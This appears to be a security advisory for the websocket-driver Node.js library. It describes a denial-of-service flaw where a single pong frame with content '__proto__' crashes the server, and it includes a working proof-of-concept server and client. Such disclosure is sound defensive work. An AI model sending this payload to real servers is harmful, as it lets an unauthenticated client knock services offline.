@@ -1,0 +1,53 @@
+websocket-driver: Denial of service triggered by client sending a single pong frame
+
+### Summary
+
+An unauthenticated remote client can trigger an instant crash and denial of service by sending a WebSocket pong frame with specific content.
+
+### Details
+
+This library lets a WebSocket connection send a ping frame to the remote peer and register a callback for when the corresponding pong frame is received. These callbacks are stored in a JavaScript object and indexed on the ping message content. This means the remote peer can invoke Object properties by sending a pong frame whose payload is the name of an Object method, for example `hasOwnProperty`. If the message names a field whose value is not a function, and the local peer never sent a ping with that content, then the local peer will attempt to call a non-function value, producing an error that crashes the process on Node.js v22 and below.
+
+### Proof of concept
+
+Given a server running `websocket-driver`:
+
+```js
+const net = require('net')
+const ws = require('websocket-driver')
+
+let server = net.createServer((conn) => {
+  let driver = ws.server()
+
+  driver.on('connect', () => {
+    if (ws.isWebSocket(driver)) driver.start()
+  })
+
+  driver.on('close', () => conn.end())
+  conn.pipe(driver.io).pipe(conn)
+})
+
+server.listen(8000)
+```
+
+A client can connect and send a single pong frame with content `__proto__`. This will cause the server to crash.
+
+```js
+const net = require('net')
+const ws = require('websocket-driver')
+
+let driver = ws.client('ws://127.0.0.1:8000/')
+let tcp = net.connect(8000, '127.0.0.1')
+tcp.pipe(driver.io).pipe(tcp)
+
+tcp.on('connect', () => {
+  driver.start()
+  driver.pong('__proto__')
+})
+```
+
+The client can also cause the server to invoke any other Object method, for example `hasOwnProperty`, as an unbound function with no arguments. To the best of our knowledge, none of the built-in Object methods have any destructive effects other than to throw an exception if called incorrectly.
+
+### Impact
+
+Users running a server using `websocket-driver` to handle WebSocket connections are vulnerable to denial of service triggered by a single frame sent by an unauthenticated client. The only known mitigation is to upgrade to a patched release.
